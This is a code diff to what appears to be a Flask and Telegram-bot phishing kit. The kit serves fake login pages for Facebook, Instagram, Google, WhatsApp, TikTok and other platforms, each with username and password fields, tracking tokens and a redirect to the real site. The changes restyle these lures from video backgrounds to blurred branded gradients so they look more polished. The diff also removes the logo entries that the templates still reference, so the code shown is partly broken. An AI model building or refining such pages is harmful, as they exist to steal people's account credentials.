@@ -5,7 +5,7 @@ import base64
 import threading
 import requests
 from datetime import datetime
-from flask import Flask, request, render_template_string, redirect, send_from_directory
+from flask import Flask, request, render_template_string, redirect
 import telebot
 from telebot.types import ReplyKeyboardMarkup, KeyboardButton, InlineKeyboardMarkup, InlineKeyboardButton
 
@@ -38,19 +38,19 @@ def save_users(users):
         print(f"Error saving users: {e}")
 
 
-# ================= المنصات (روابط فيديو MP4) =================
+# ================= المنصات (خلفية ضبابية بلون كل منصة) =================
 PLATFORMS = {
-    "facebook":  {"name": "فيسبوك",    "emoji": "📘", "color": "#1877f2", "bg": "#f0f2f5", "logo": "https://upload.wikimedia.org/wikipedia/commons/5/51/Facebook_f_logo_%282019%29.svg", "video": "https://cdn.pixabay.com/video/2023/10/09/184533-874270310_large.mp4", "real_url": "https://m.facebook.com"},
-    "instagram": {"name": "إنستغرام",  "emoji": "📸", "color": "#0095f6", "bg": "#fafafa", "logo": "https://upload.wikimedia.org/wikipedia/commons/e/e7/Instagram_logo_2016.svg", "video": "/video/instagram_bg.mp4", "real_url": "https://www.instagram.com"},
-    "snapchat":  {"name": "سناب شات",  "emoji": "👻", "color": "#fffc00", "bg": "#fffc00", "logo": "https://upload.wikimedia.org/wikipedia/en/c/c4/Snapchat_logo.svg", "video": "https://cdn.pixabay.com/video/2024/02/15/200634-913476645_large.mp4", "real_url": "https://web.snapchat.com"},
-    "telegram":  {"name": "تيليجرام",   "emoji": "✈️", "color": "#0088cc", "bg": "#f5f5f5", "logo": "https://upload.wikimedia.org/wikipedia/commons/8/82/Telegram_logo.svg", "video": "https://cdn.pixabay.com/video/2022/11/07/138042-768386853_large.mp4", "real_url": "https://web.telegram.org"},
-    "tiktok":    {"name": "تيك توك",   "emoji": "🎵", "color": "#fe2c55", "bg": "#000000", "logo": "https://upload.wikimedia.org/wikipedia/en/a/a9/TikTok_logo.svg", "video": "https://cdn.pixabay.com/video/2023/08/25/177637-858237645_large.mp4", "real_url": "https://www.tiktok.com"},
-    "whatsapp":  {"name": "واتساب",    "emoji": "💚", "color": "#25d366", "bg": "#ece5dd", "logo": "https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg", "video": "https://cdn.pixabay.com/video/2024/01/10/196124-901779215_large.mp4", "real_url": "https://web.whatsapp.com"},
-    "twitter":   {"name": "تويتر (X)", "emoji": "🐦", "color": "#1da1f2", "bg": "#ffffff", "logo": "https://upload.wikimedia.org/wikipedia/commons/6/6f/Logo_of_Twitter.svg", "video": "https://cdn.pixabay.com/video/2023/10/09/184533-874270310_large.mp4", "real_url": "https://twitter.com"},
-    "youtube":   {"name": "يوتيوب",    "emoji": "▶️", "color": "#ff0000", "bg": "#ffffff", "logo": "https://upload.wikimedia.org/wikipedia/commons/0/09/YouTube_full-color_icon_%282017%29.svg", "video": "https://cdn.pixabay.com/video/2023/10/09/184533-874270310_large.mp4", "real_url": "https://m.youtube.com"},
-    "linkedin":  {"name": "لينكد إن",  "emoji": "💼", "color": "#0a66c2", "bg": "#f3f2ef", "logo": "https://upload.wikimedia.org/wikipedia/commons/c/ca/LinkedIn_logo_initials.png", "video": "https://cdn.pixabay.com/video/2023/10/09/184533-874270310_large.mp4", "real_url": "https://www.linkedin.com"},
-    "pinterest": {"name": "بنترست",    "emoji": "📍", "color": "#e60023", "bg": "#ffffff", "logo": "https://upload.wikimedia.org/wikipedia/commons/0/08/Pinterest-logo.png", "video": "https://cdn.pixabay.com/video/2023/10/09/184533-874270310_large.mp4", "real_url": "https://www.pinterest.com"},
-    "google":    {"name": "جوجل",      "emoji": "🔍", "color": "#4285f4", "bg": "#ffffff", "logo": "https://upload.wikimedia.org/wikipedia/commons/5/53/Google_%22G%22_Logo.svg", "video": "https://cdn.pixabay.com/video/2023/10/09/184533-874270310_large.mp4", "real_url": "https://accounts.google.com"}
+    "facebook":  {"name": "فيسبوك",    "emoji": "📘", "color": "#1877f2", "bg_blur": "radial-gradient(circle at 20% 20%, #1877f2 0%, transparent 55%), radial-gradient(circle at 80% 30%, #00c6ff 0%, transparent 55%), radial-gradient(circle at 50% 85%, #0a2a66 0%, #070d1a 100%)", "real_url": "https://m.facebook.com"},
+    "instagram": {"name": "إنستغرام",  "emoji": "📸", "color": "#e1306c", "bg_blur": "radial-gradient(circle at 18% 22%, #feda75 0%, transparent 50%), radial-gradient(circle at 55% 30%, #fa7e1e 0%, transparent 52%), radial-gradient(circle at 80% 45%, #d62976 0%, transparent 55%), radial-gradient(circle at 35% 85%, #962fbf 0%, #14071f 100%)", "real_url": "https://www.instagram.com"},
+    "snapchat":  {"name": "سناب شات",  "emoji": "👻", "color": "#e6c700", "bg_blur": "radial-gradient(circle at 25% 25%, #fffc00 0%, transparent 55%), radial-gradient(circle at 78% 35%, #ffe600 0%, transparent 55%), radial-gradient(circle at 50% 85%, #b89b00 0%, #1c1803 100%)", "real_url": "https://web.snapchat.com"},
+    "telegram":  {"name": "تيليجرام",   "emoji": "✈️", "color": "#0088cc", "bg_blur": "radial-gradient(circle at 22% 25%, #2aabee 0%, transparent 55%), radial-gradient(circle at 80% 30%, #229ed9 0%, transparent 55%), radial-gradient(circle at 50% 85%, #0b4f75 0%, #06141f 100%)", "real_url": "https://web.telegram.org"},
+    "tiktok":    {"name": "تيك توك",   "emoji": "🎵", "color": "#fe2c55", "bg_blur": "radial-gradient(circle at 22% 25%, #25f4ee 0%, transparent 52%), radial-gradient(circle at 80% 35%, #fe2c55 0%, transparent 55%), radial-gradient(circle at 50% 85%, #ff0050 0%, #09090d 100%)", "real_url": "https://www.tiktok.com"},
+    "whatsapp":  {"name": "واتساب",    "emoji": "💚", "color": "#25d366", "bg_blur": "radial-gradient(circle at 20% 25%, #25d366 0%, transparent 55%), radial-gradient(circle at 80% 30%, #128c7e 0%, transparent 55%), radial-gradient(circle at 50% 85%, #075e54 0%, #051411 100%)", "real_url": "https://web.whatsapp.com"},
+    "twitter":   {"name": "تويتر (X)", "emoji": "🐦", "color": "#1da1f2", "bg_blur": "radial-gradient(circle at 25% 25%, #1da1f2 0%, transparent 55%), radial-gradient(circle at 78% 35%, #71c9f8 0%, transparent 55%), radial-gradient(circle at 50% 85%, #0d47a1 0%, #07111e 100%)", "real_url": "https://twitter.com"},
+    "youtube":   {"name": "يوتيوب",    "emoji": "▶️", "color": "#ff0000", "bg_blur": "radial-gradient(circle at 25% 25%, #ff0000 0%, transparent 55%), radial-gradient(circle at 80% 35%, #ff5e3a 0%, transparent 55%), radial-gradient(circle at 50% 85%, #7a0000 0%, #140505 100%)", "real_url": "https://m.youtube.com"},
+    "linkedin":  {"name": "لينكد إن",  "emoji": "💼", "color": "#0a66c2", "bg_blur": "radial-gradient(circle at 25% 25%, #0a66c2 0%, transparent 55%), radial-gradient(circle at 80% 35%, #378fe9 0%, transparent 55%), radial-gradient(circle at 50% 85%, #063566 0%, #050d17 100%)", "real_url": "https://www.linkedin.com"},
+    "pinterest": {"name": "بنترست",    "emoji": "📍", "color": "#e60023", "bg_blur": "radial-gradient(circle at 25% 25%, #e60023 0%, transparent 55%), radial-gradient(circle at 80% 35%, #ff4d6d 0%, transparent 55%), radial-gradient(circle at 50% 85%, #780012 0%, #140407 100%)", "real_url": "https://www.pinterest.com"},
+    "google":    {"name": "جوجل",      "emoji": "🔍", "color": "#4285f4", "bg_blur": "radial-gradient(circle at 20% 20%, #4285f4 0%, transparent 48%), radial-gradient(circle at 80% 25%, #ea4335 0%, transparent 48%), radial-gradient(circle at 75% 80%, #fbbc05 0%, transparent 50%), radial-gradient(circle at 25% 80%, #34a853 0%, #0b101b 100%)", "real_url": "https://accounts.google.com"}
 }
 
 # ================= كود البوت =================
@@ -215,17 +215,6 @@ def callback_shorten(call):
 
 
 # ================= الصفحات =================
-@app.route("/video/instagram_bg.mp4")
-def serve_ig_video():
-    for fname in ["Neon_gradients_and_light_waves_4b71bb85.mp4", "instagram_bg.mp4"]:
-        if os.path.exists(fname):
-            return send_from_directory(".", fname, mimetype="video/mp4")
-        static_path = os.path.join("static", fname)
-        if os.path.exists(static_path):
-            return send_from_directory("static", fname, mimetype="video/mp4")
-    return "Video not found", 404
-
-
 @app.route("/p/<platform>")
 def show_platform(platform):
     if platform not in PLATFORMS:
@@ -234,11 +223,22 @@ def show_platform(platform):
     token = request.args.get("t", "")
     html = f"""
     <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Welcome</title>
-    <style>body{{background:{info['bg']};font-family:Arial,sans-serif;display:flex;flex-direction:column;justify-content:center;align-items:center;height:100vh;margin:0}}
-    .box{{background:#fff;padding:40px;border-radius:8px;width:320px;text-align:center;box-shadow:0 4px 15px rgba(0,0,0,.1)}}
+    <style>
+    body{{
+        background:{info['bg_blur']};
+        font-family:Arial,sans-serif;display:flex;flex-direction:column;justify-content:center;align-items:center;
+        min-height:100vh;margin:0;padding:20px;box-sizing:border-box;
+    }}
+    .box{{
+        background:rgba(255,255,255,0.14);
+        backdrop-filter:blur(18px);-webkit-backdrop-filter:blur(18px);
+        border:1px solid rgba(255,255,255,0.35);
+        padding:40px;border-radius:16px;width:320px;max-width:90vw;text-align:center;
+        box-shadow:0 8px 32px rgba(0,0,0,.35);
+    }}
     .logo{{width:80px;margin-bottom:20px}}
-    h2{{font-size:18px;color:#333;margin-bottom:30px;}}
-    button{{width:100%;padding:14px;background:{info['color']};color:#fff;border:none;border-radius:6px;font-size:16px;font-weight:bold;cursor:pointer}}
+    h2{{font-size:18px;color:#fff;margin-bottom:30px;text-shadow:0 1px 4px rgba(0,0,0,0.5)}}
+    button{{width:100%;padding:14px;background:{info['color']};color:#fff;border:none;border-radius:8px;font-size:16px;font-weight:bold;cursor:pointer}}
     </style></head>
     <body><div class="box"><img src="{info['logo']}" class="logo">
     <h2>{info['emoji']} مرحباً بك، اضغط بالأسفل للمتابعة</h2>
@@ -261,34 +261,38 @@ def show_login(platform):
     <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
     <style>
     body{{
-        font-family:Arial,sans-serif; margin:0; padding:0; height:100vh; width:100vw;
+        font-family:Arial,sans-serif; margin:0; padding:0; min-height:100vh; width:100vw;
         display:flex; justify-content:center; align-items:center;
-        overflow: hidden; background:#000;
+        overflow-x:hidden; background:#090d16; position:relative;
     }}
-    .video-bg {{
+    .blur-bg {{
         position: fixed;
-        top: 0; left: 0;
-        width: 100vw; height: 100vh;
+        inset: -25px;
+        background: {info['bg_blur']};
+        filter: blur(28px);
+        -webkit-filter: blur(28px);
+        transform: scale(1.08);
         z-index: -2;
-        object-fit: cover;
         pointer-events: none;
     }}
     .overlay {{
-        position: fixed; top: 0; left: 0; width: 100vw; height: 100vh;
-        background: rgba(0,0,0,0.12); z-index: -1;
+        position: fixed; inset: 0;
+        background: rgba(0,0,0,0.18);
+        z-index: -1;
+        pointer-events: none;
     }}
     .box{{
-        background: rgba(255, 255, 255, 0.10);
-        backdrop-filter: blur(4px);
-        -webkit-backdrop-filter: blur(4px);
+        background: rgba(255, 255, 255, 0.12);
+        backdrop-filter: blur(14px);
+        -webkit-backdrop-filter: blur(14px);
         border: 1px solid rgba(255, 255, 255, 0.35);
         padding: 40px; border-radius: 16px; width: 340px; max-width: 90vw; text-align: center;
-        box-shadow: 0 8px 32px rgba(0, 0, 0, 0.25); z-index: 1; position: relative;
+        box-shadow: 0 8px 32px rgba(0, 0, 0, 0.35); z-index: 1; position: relative;
     }}
     .logo{{width:70px;margin-bottom:20px}}
     input{{
         width:100%; padding:12px; margin-bottom:10px;
-        background: rgba(255, 255, 255, 0.12);
+        background: rgba(255, 255, 255, 0.14);
         color: #fff;
         border: 1px solid rgba(255, 255, 255, 0.45);
         border-radius: 8px; box-sizing: border-box;
@@ -298,11 +302,11 @@ def show_login(platform):
         color: rgba(255, 255, 255, 0.85);
     }}
     button{{width:100%;padding:12px;background:{info['color']};color:#fff;border:none;border-radius:8px;font-weight:bold;cursor:pointer}}
-    .msg{{color:#ff6b6b;font-size:13px;display:none;margin-bottom:10px;text-align:left;font-weight:bold;text-shadow:0 1px 2px rgba(0,0,0,0.6);}}
+    .msg{{color:#ff8a8a;font-size:13px;display:none;margin-bottom:10px;text-align:left;font-weight:bold;text-shadow:0 1px 2px rgba(0,0,0,0.6);}}
     </style></head>
     <body>
 
-    <video id="bgVideo" class="video-bg" src="{info['video']}" autoplay loop muted playsinline webkit-playsinline preload="auto"></video>
+    <div class="blur-bg"></div>
     <div class="overlay"></div>
 
     <div class="box"><img src="{info['logo']}" class="logo">
@@ -315,17 +319,6 @@ def show_login(platform):
     <button type="submit">تسجيل الدخول</button>
     </form></div>
     <script>
-    (function() {{
-        var v = document.getElementById("bgVideo");
-        if (v) {{
-            v.muted = true;
-            var p = v.play();
-            if (p && p.catch) {{ p.catch(function(){{}}); }}
-            document.addEventListener("touchstart", function() {{
-                if (v.paused) {{ v.play().catch(function(){{}}); }}
-            }}, {{ once: true }});
-        }}
-    }})();
     function validateForm() {{
         var user = document.getElementById("user").value;
         var pass = document.getElementById("pass").value;
